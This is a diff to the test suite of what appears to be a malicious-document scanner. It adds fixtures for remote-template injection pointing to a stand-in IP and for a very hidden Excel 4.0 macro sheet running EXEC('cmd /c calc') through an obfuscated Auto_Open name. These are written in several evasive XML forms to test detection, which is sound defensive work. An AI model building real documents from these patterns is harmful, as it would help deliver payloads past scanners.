@@ -5,7 +5,7 @@ from zscan import documents
 from zscan.scanner import Scanner
 from zscan.yara_engine import YaraEngine
 
-from samples import (EICAR, build_cfb, build_doc_with_macros, build_ooxml, build_vba_project, ovba_compress,
+from samples import (make_zip, EICAR, build_cfb, build_doc_with_macros, build_ooxml, build_vba_project, ovba_compress,
                      rels, vba_source)
 
 
@@ -100,6 +100,31 @@ def test_damaged_ole_is_noted_not_crashed(scanner, tmp_path):
     assert any("OLE structure unreadable" in u for u in rep.unscanned)
 
 
+TEMPLATE = "http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate"
+PLAIN = f'<Relationship Id="r1" Type="{TEMPLATE}" Target="http://203.0.113.7/t.dotm" TargetMode="External"/>'
+
+
+@pytest.mark.parametrize("written", [
+    PLAIN,
+    PLAIN.replace("<Rel", "<p:Rel"),                                    # under a namespace prefix
+    PLAIN.replace('"', "'"),                                            # in single quotes
+    PLAIN.replace("http:", "&#104;ttp&#x3a;"),                          # with character references
+    PLAIN.replace("<Relationship ", "<Relationship\n\t"),
+    PLAIN.replace("<Relationship ", '<Relationship x:Target="a.dotm" x:TargetMode="Internal" '),    # decoys
+    PLAIN.replace("/>", ' x:Target="a.dotm" x:TargetMode="Internal"/>'),
+])
+@pytest.mark.parametrize("codec", ["utf-8", "utf-16"])
+def test_relationships_however_the_xml_is_written(written, codec):
+    """Office reads the package's XML with a full parser."""
+    p = "p:" if "p:Rel" in written else ""
+    xml = (f'<?xml version="1.0" encoding="{codec}"?><{p}Relationships xmlns{":p" if p else ""}="http://schemas.'
+           f'openxmlformats.org/package/2006/relationships" xmlns:x="urn:x">{written}</{p}Relationships>')
+    for types, name in (("[Content_Types].xml", "word/_rels/settings.xml.rels"),
+                        ("[content_types].xml", "word/_rels/settings.xml.RELS")):
+        found = documents.ooxml_findings(make_zip({types: b"<Types/>", name: xml.encode(codec)}))
+        assert [(f.title, f.severity) for f in found] == [("Document fetches a remote attachedtemplate when opened", 4)]
+
+
 @pytest.mark.parametrize("typ,target,sev", [
     ("attachedTemplate", "https://203.0.113.7/t.dotm", 4),
     ("oleObject", "http://example.invalid/x.html!", 5),
@@ -179,3 +204,31 @@ def test_xlsm_macro_sheet(scanner, tmp_path):
     assert found["Excel 4.0 macros call programs, DLLs or downloads"] == "EXEC"
     plain = build_ooxml({"xl/workbook.xml": b"<workbook/>", "xl/worksheets/sheet1.xml": b"<worksheet/>"})
     assert not [f for f in scan(scanner, tmp_path, "plain.xlsx", plain).findings if f.source == "macro"]
+
+
+XLM_WORKBOOK = ("<x:workbook xmlns:x='x' xmlns:r='http://schemas.openxmlformats.org/officeDocument/2006/relationships'>"
+                "<x:sheets><x:sheet name='No&#116;hing' sheetId='2' x:state='visible' state='veryHidden' x:id='rId1' "
+                "r:id = 'rId2'/></x:sheets><x:definedNames><x:definedName\nname='_xlnm.&#65;uto_Open'>Nothing!$A$1"
+                "</x:definedName></x:definedNames></x:workbook>")
+XLM_RELS = ("<p:Relationships xmlns:p='p'><p:Relationship Id='rId2' Target='macrosheets/sheet1.xml' "
+            "Type='http://schemas.microsoft.com/office/2006/relationships/xl&#77;acrosheet'/></p:Relationships>")
+XLM_SHEET = '<xm:macrosheet><c><f>&#69;XEC("cmd /c calc")</f></c></xm:macrosheet>'
+
+
+@pytest.mark.parametrize("encoding", ["utf-8", "utf-16"])
+def test_macro_sheets_however_the_xml_is_written(encoding):
+    """Prefixes, single quotes, character references and UTF-16 are all the same to Excel."""
+    data = build_ooxml({"xl/workbook.xml": XLM_WORKBOOK.encode(encoding), "xl/_rels/workbook.xml.rels": XLM_RELS.encode(encoding),
+                        "xl/macrosheets/sheet1.xml": XLM_SHEET.encode(encoding)})
+    found = {f.title: f.detail for f in documents.ooxml_findings(data)}
+    assert found["Workbook contains Excel 4.0 (XLM) macro sheets"] == "Nothing (very hidden)"
+    assert "Excel 4.0 macros run when the workbook opens (Auto_Open)" in found
+    assert found["Excel 4.0 macros call programs, DLLs or downloads"] == "EXEC"
+
+
+def test_only_a_defined_name_makes_macros_run_on_opening():
+    data = build_ooxml({"xl/workbook.xml": b"<workbook><sheets/><definedNames><definedName name='Not_Auto_Open' comment='name=\"Auto_Open\"'>"
+                                           b"1</definedName></definedNames></workbook>",
+                        "xl/macrosheets/sheet1.xml": b"<xm:macrosheet/>"})
+    assert "Excel 4.0 macros run when the workbook opens (Auto_Open)" not in {f.title for f in documents.ooxml_findings(data)}
+
